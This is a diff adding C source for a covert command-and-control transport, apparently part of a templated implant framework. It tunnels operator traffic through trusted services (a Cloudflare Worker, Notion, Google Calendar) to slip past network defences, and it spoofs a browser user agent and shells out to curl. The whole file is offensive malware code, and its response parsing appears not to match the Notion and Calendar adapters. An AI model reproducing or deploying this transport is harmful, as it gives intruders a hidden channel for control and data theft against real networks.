@@ -1,0 +1,375 @@
+#include "transport_saas.h"
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+/* SaaS transport: the C2 lives behind a service API the network already trusts.
+   One request path, three adapters (Cloudflare Worker, Notion, Google Calendar).
+   Upload is one request, the answer is polled a few times, as with a dead drop.
+
+   Every adapter stores the payload as base64 inside a JSON field, because the
+   services reject binary bodies and rewrite some characters. */
+
+#define SAAS_PROVIDER      "{{ config.saas_provider | default('worker') }}"
+#define SAAS_BASE_URL      "{{ config.saas_base_url | default('https://c2.example.workers.dev') }}"
+#define SAAS_TOKEN         "{{ config.saas_token | default('') }}"
+#define SAAS_CHANNEL       "{{ config.saas_channel | default('default') }}"
+#define SAAS_AGENT         "{{ config.agent_id | default('agent') }}"
+#define SAAS_POLL_MAX      {{ config.saas_poll_max | default(6) }}
+#define SAAS_POLL_SECONDS  {{ config.saas_poll_seconds | default(5) }}
+
+static const char *B64C = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+
+static char *saas_b64(const unsigned char *data, int len) {
+    if (!data || len <= 0) return NULL;
+    int out_len = ((len + 2) / 3) * 4;
+    char *out = (char *)malloc(out_len + 1);
+    if (!out) return NULL;
+    int i = 0, o = 0;
+    while (i < len) {
+        int b0 = data[i++];
+        int b1 = i < len ? data[i++] : -1;
+        int b2 = i < len ? data[i++] : -1;
+        out[o++] = B64C[b0 >> 2];
+        out[o++] = B64C[((b0 & 3) << 4) | (b1 >= 0 ? (b1 >> 4) : 0)];
+        out[o++] = b1 >= 0 ? B64C[((b1 & 15) << 2) | (b2 >= 0 ? (b2 >> 6) : 0)] : '=';
+        out[o++] = b2 >= 0 ? B64C[b2 & 63] : '=';
+    }
+    out[o] = '\0';
+    return out;
+}
+
+static int saas_url_parse(const char *url, char *host, int hsz, int *port, char *path, int psz) {
+    int https = 0;
+    const char *p = url;
+    if (strncmp(p, "https://", 8) == 0) { https = 1; p += 8; }
+    else if (strncmp(p, "http://", 7) == 0) { p += 7; }
+    else return -1;
+    *port = https ? 443 : 80;
+    const char *sl = strchr(p, '/');
+    const char *co = strchr(p, ':');
+    int hlen;
+    if (co && (!sl || co < sl)) { hlen = (int)(co - p); *port = atoi(co + 1); }
+    else if (sl) hlen = (int)(sl - p);
+    else hlen = (int)strlen(p);
+    if (hlen >= hsz) hlen = hsz - 1;
+    memcpy(host, p, hlen); host[hlen] = '\0';
+    strncpy(path, sl ? sl : "/", psz - 1); path[psz - 1] = '\0';
+    return https;
+}
+
+#ifdef _WIN32
+
+#include <windows.h>
+#include <winhttp.h>
+#include "winhttp_dynamic.h"
+
+static char *saas_http(const char *url, const char *method, const char *extra,
+                       const void *data, int data_len, int *out_len) {
+    if (out_len) *out_len = 0;
+    char host[256], path[1024];
+    int port = 0, https = saas_url_parse(url, host, sizeof(host), &port, path, sizeof(path));
+    if (https < 0) return NULL;
+    wchar_t whost[256], wpath[1024];
+    MultiByteToWideChar(CP_ACP, 0, host, -1, whost, 256);
+    MultiByteToWideChar(CP_ACP, 0, path, -1, wpath, 1024);
+
+    HINTERNET ses = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+                                WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+    if (!ses) return NULL;
+    HINTERNET con = WinHttpConnect(ses, whost, (INTERNET_PORT)port, 0);
+    if (!con) { WinHttpCloseHandle(ses); return NULL; }
+    wchar_t wmethod[8];
+    MultiByteToWideChar(CP_ACP, 0, method, -1, wmethod, 8);
+    DWORD flags = https ? WINHTTP_FLAG_SECURE : 0;
+    HINTERNET req = WinHttpOpenRequest(con, wmethod, wpath, NULL,
+                                       WINHTTP_NO_REFERER, WINHTTP_DEFAULT_ACCEPT_TYPES, flags);
+    if (!req) { WinHttpCloseHandle(con); WinHttpCloseHandle(ses); return NULL; }
+    if (extra && extra[0]) {
+        wchar_t wextra[2048];
+        MultiByteToWideChar(CP_ACP, 0, extra, -1, wextra, 2048);
+        WinHttpAddRequestHeaders(req, wextra, (DWORD)-1, WINHTTP_ADDREQ_FLAG_ADD);
+    }
+    BOOL ok = WinHttpSendRequest(req, WINHTTP_NO_ADDITIONAL_HEADERS, 0,
+                                 (LPVOID)data, (DWORD)data_len, (DWORD)data_len, 0);
+    if (ok) ok = WinHttpReceiveResponse(req, NULL);
+    char *result = NULL;
+    if (ok) {
+        DWORD cap = 65536, got = 0, total = 0;
+        result = (char *)malloc(cap);
+        while (result && WinHttpReadData(req, result + total, cap - total - 1, &got) && got > 0) {
+            total += got;
+            if (cap - total < 4096) { cap *= 2; result = (char *)realloc(result, cap); }
+        }
+        if (result) { result[total] = '\0'; if (out_len) *out_len = (int)total; }
+    }
+    WinHttpCloseHandle(req);
+    WinHttpCloseHandle(con);
+    WinHttpCloseHandle(ses);
+    return result;
+}
+
+#else
+
+#include <unistd.h>
+#include <sys/socket.h>
+#include <sys/time.h>
+#include <netdb.h>
+
+static char *saas_native(const char *host, int port, const char *method, const char *path,
+                         const char *extra, const void *data, int data_len, int *out_len) {
+    if (out_len) *out_len = 0;
+    struct addrinfo hints = {0}, *res = NULL;
+    hints.ai_family = AF_UNSPEC; hints.ai_socktype = SOCK_STREAM;
+    char ps[8]; snprintf(ps, sizeof(ps), "%d", port);
+    if (getaddrinfo(host, ps, &hints, &res) != 0 || !res) return NULL;
+    int s = socket(res->ai_family, SOCK_STREAM, res->ai_protocol);
+    if (s >= 0) {
+        struct timeval tv = {30, 0};
+        setsockopt(s, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
+        setsockopt(s, SOL_SOCKET, SO_SNDTIMEO, &tv, sizeof(tv));
+        if (connect(s, res->ai_addr, res->ai_addrlen) != 0) { close(s); s = -1; }
+    }
+    freeaddrinfo(res);
+    if (s < 0) return NULL;
+
+    char hdr[4096]; int hp = 0;
+    hp += snprintf(hdr + hp, sizeof(hdr) - hp,
+                   "%s %s HTTP/1.1\r\nHost: %s\r\nConnection: close\r\nUser-Agent: Mozilla/5.0\r\n",
+                   method, path, host);
+    if (extra && extra[0])
+        hp += snprintf(hdr + hp, sizeof(hdr) - hp, "%s", extra);
+    if (data && data_len > 0)
+        hp += snprintf(hdr + hp, sizeof(hdr) - hp, "Content-Length: %d\r\n", data_len);
+    hp += snprintf(hdr + hp, sizeof(hdr) - hp, "\r\n");
+    send(s, hdr, hp, 0);
+    if (data && data_len > 0) {
+        const char *bp = (const char *)data; int sent = 0;
+        while (sent < data_len) {
+            int n = (int)send(s, bp + sent, data_len - sent, 0);
+            if (n <= 0) break;
+            sent += n;
+        }
+    }
+    int cap = 16384, rlen = 0;
+    char *rbuf = (char *)malloc(cap);
+    if (!rbuf) { close(s); return NULL; }
+    while (1) {
+        if (rlen + 4096 >= cap) {
+            char *nb = (char *)realloc(rbuf, cap * 2);
+            if (!nb) break;
+            rbuf = nb; cap *= 2;
+        }
+        int n = (int)recv(s, rbuf + rlen, cap - rlen - 1, 0);
+        if (n <= 0) break;
+        rlen += n;
+    }
+    close(s);
+    if (!rlen) { free(rbuf); return NULL; }
+    rbuf[rlen] = '\0';
+    char *split = strstr(rbuf, "\r\n\r\n");
+    if (!split) { free(rbuf); return NULL; }
+    split += 4;
+    int blen = (int)(rbuf + rlen - split);
+    char *result = (char *)malloc(blen + 1);
+    if (!result) { free(rbuf); return NULL; }
+    memcpy(result, split, blen); result[blen] = '\0';
+    free(rbuf);
+    if (out_len) *out_len = blen;
+    return result;
+}
+
+static char *saas_http(const char *url, const char *method, const char *extra,
+                       const void *data, int data_len, int *out_len) {
+    char host[256], path[2048];
+    int port = 0, https = saas_url_parse(url, host, sizeof(host), &port, path, sizeof(path));
+    if (https < 0) return NULL;
+    if (!https) return saas_native(host, port, method, path, extra, data, data_len, out_len);
+
+    /* TLS under curl, as the other HTTPS transport does. */
+    char cmd[4096], tmp[256];
+    snprintf(tmp, sizeof(tmp), "/tmp/.saas_%d", (int)getpid());
+    if (data && data_len > 0) {
+        FILE *f = fopen(tmp, "wb");
+        if (!f) return NULL;
+        fwrite(data, 1, data_len, f);
+        fclose(f);
+    }
+    snprintf(cmd, sizeof(cmd),
+             "curl -s -X %s%s%s --data-binary @%s '%s' 2>/dev/null",
+             method,
+             (extra && extra[0]) ? " -H " : "",
+             (extra && extra[0]) ? extra : "",
+             tmp, url);
+    if (!data || data_len <= 0) {
+        snprintf(cmd, sizeof(cmd),
+                 "curl -s -X %s%s%s '%s' 2>/dev/null",
+                 method,
+                 (extra && extra[0]) ? " -H " : "",
+                 (extra && extra[0]) ? extra : "", url);
+    }
+    FILE *p = popen(cmd, "r");
+    unlink(tmp);
+    if (!p) return NULL;
+    char *result = NULL; int rlen = 0; char buf[4096]; int got;
+    while ((got = (int)fread(buf, 1, sizeof(buf), p)) > 0) {
+        result = (char *)realloc(result, rlen + got + 1);
+        memcpy(result + rlen, buf, got);
+        rlen += got;
+    }
+    pclose(p);
+    if (result) result[rlen] = '\0';
+    if (out_len) *out_len = rlen;
+    return result;
+}
+
+#endif
+
+/* The services want their own request shape; only these three functions change
+   between providers. */
+
+static void saas_up_target(char *url, int usz, char *path, int psz) {
+    if (strcmp(SAAS_PROVIDER, "notion") == 0) {
+        snprintf(url, usz, "%s/v1/pages", SAAS_BASE_URL);
+        snprintf(path, psz, "/v1/pages");
+    } else if (strcmp(SAAS_PROVIDER, "calendar") == 0) {
+        snprintf(url, usz, "%s/calendar/v3/calendars/%s/events", SAAS_BASE_URL, SAAS_CHANNEL);
+        snprintf(path, psz, "/calendar/v3/calendars/%s/events", SAAS_CHANNEL);
+    } else {
+        snprintf(url, usz, "%s/in", SAAS_BASE_URL);
+        snprintf(path, psz, "/in");
+    }
+}
+
+static void saas_down_target(char *url, int usz, const char *nonce) {
+    if (strcmp(SAAS_PROVIDER, "notion") == 0) {
+        snprintf(url, usz, "%s/v1/databases/%s/query", SAAS_BASE_URL, SAAS_CHANNEL);
+    } else if (strcmp(SAAS_PROVIDER, "calendar") == 0) {
+        snprintf(url, usz,
+                 "%s/calendar/v3/calendars/%s/events?privateExtendedProperty=agent%%3D%s&singleEvents=true&maxResults=1",
+                 SAAS_BASE_URL, SAAS_CHANNEL, SAAS_AGENT);
+    } else {
+        snprintf(url, usz, "%s/out?c=%s&n=%s", SAAS_BASE_URL, SAAS_CHANNEL, nonce);
+    }
+}
+
+static char *saas_up_body(const char *b64, const char *nonce) {
+    char *body = (char *)calloc(1, strlen(b64) + 1024);
+    if (!body) return NULL;
+    if (strcmp(SAAS_PROVIDER, "notion") == 0) {
+        sprintf(body,
+                "{\"parent\":{\"database_id\":\"%s\"},\"properties\":{"
+                "\"Name\":{\"title\":[{\"text\":{\"content\":\"%s-%s\"}}]},"
+                "\"Data\":{\"rich_text\":[{\"text\":{\"content\":\"%s\"}}]}}}",
+                SAAS_CHANNEL, SAAS_AGENT, nonce, b64);
+    } else if (strcmp(SAAS_PROVIDER, "calendar") == 0) {
+        sprintf(body,
+                "{\"summary\":\"%s-%s\",\"description\":\"%s\","
+                "\"start\":{\"dateTime\":\"2026-01-01T00:00:00Z\"},"
+                "\"end\":{\"dateTime\":\"2026-01-01T00:01:00Z\"},"
+                "\"extendedProperties\":{\"private\":{\"agent\":\"%s\"}}}",
+                SAAS_AGENT, nonce, b64, SAAS_AGENT);
+    } else {
+        sprintf(body, "{\"c\":\"%s\",\"n\":\"%s\",\"d\":\"%s\"}", SAAS_CHANNEL, nonce, b64);
+    }
+    return body;
+}
+
+/* Find the first "d":"..." and copy the value out, so the caller sees the same
+   bytes the operator sent whatever the provider wrapped them in. */
+static char *saas_extract(const char *json, int len, int *out_len) {
+    if (!json || len <= 0) return NULL;
+    const char *key = strstr(json, "\"d\"");
+    if (!key) return NULL;
+    key += 3;
+    while (*key == ' ' || *key == '\t' || *key == '\r' || *key == '\n') key++;
+    if (*key != ':') return NULL;
+    key++;
+    while (*key == ' ' || *key == '\t' || *key == '\r' || *key == '\n') key++;
+    if (*key != '"') return NULL;
+    key++;
+    const char *end = strchr(key, '"');
+    if (!end) return NULL;
+    int n = (int)(end - key);
+    char *out = (char *)malloc(n + 1);
+    if (!out) return NULL;
+    int o = 0;
+    for (int i = 0; i < n; i++) {
+        if (key[i] == '\\' && i + 1 < n) {
+            i++;
+            if (key[i] == 'n') out[o++] = '\n';
+            else if (key[i] == 't') out[o++] = '\t';
+            else if (key[i] == 'r') out[o++] = '\r';
+            else out[o++] = key[i];
+        } else {
+            out[o++] = key[i];
+        }
+    }
+    out[o] = '\0';
+    if (out_len) *out_len = o;
+    return out;
+}
+
+static char *saas_request(const char *path, const char *hdrs,
+                          const void *body, int body_len, int *resp_len) {
+    (void)hdrs;
+    if (resp_len) *resp_len = 0;
+
+    /* Upload: path\nhdrs\nbody -> base64 -> provider field. */
+    int meta = (int)strlen(path) + 2 + (hdrs ? (int)strlen(hdrs) : 0);
+    int total = meta + body_len;
+    unsigned char *pkt = (unsigned char *)calloc(1, total);
+    if (!pkt) return NULL;
+    int pos = 0;
+    memcpy(pkt + pos, path, strlen(path)); pos += (int)strlen(path);
+    pkt[pos++] = '\n';
+    if (hdrs) { memcpy(pkt + pos, hdrs, strlen(hdrs)); pos += (int)strlen(hdrs); }
+    pkt[pos++] = '\n';
+    if (body && body_len > 0) memcpy(pkt + pos, body, body_len);
+
+    char *b64 = saas_b64(pkt, total);
+    free(pkt);
+    if (!b64) return NULL;
+
+    char nonce[16];
+    snprintf(nonce, sizeof(nonce), "%08x", (unsigned int)(rand() & 0xffffffff));
+
+    char url[1024], upath[1024];
+    saas_up_target(url, sizeof(url), upath, sizeof(upath));
+    char *payload = saas_up_body(b64, nonce);
+    free(b64);
+    if (!payload) return NULL;
+
+    char extra[1024];
+    snprintf(extra, sizeof(extra),
+             "Authorization: Bearer %s\r\nContent-Type: application/json\r\n", SAAS_TOKEN);
+    int ignored = 0;
+    char *first = saas_http(url, "POST", extra, payload, (int)strlen(payload), &ignored);
+    free(payload);
+    free(first);
+
+    /* Poll for the answer. */
+    for (int i = 0; i < SAAS_POLL_MAX; i++) {
+#ifdef _WIN32
+        Sleep(SAAS_POLL_SECONDS * 1000);
+#else
+        sleep(SAAS_POLL_SECONDS);
+#endif
+        char durl[1024];
+        saas_down_target(durl, sizeof(durl), nonce);
+        int rlen = 0;
+        char *resp = saas_http(durl, "GET", extra, NULL, 0, &rlen);
+        if (!resp) continue;
+        int clen = 0;
+        char *out = saas_extract(resp, rlen, &clen);
+        free(resp);
+        if (out && clen > 0) {
+            if (resp_len) *resp_len = clen;
+            return out;
+        }
+        free(out);
+    }
+    return NULL;
+}
+
+const transport_t tr_saas = { "saas", saas_request };
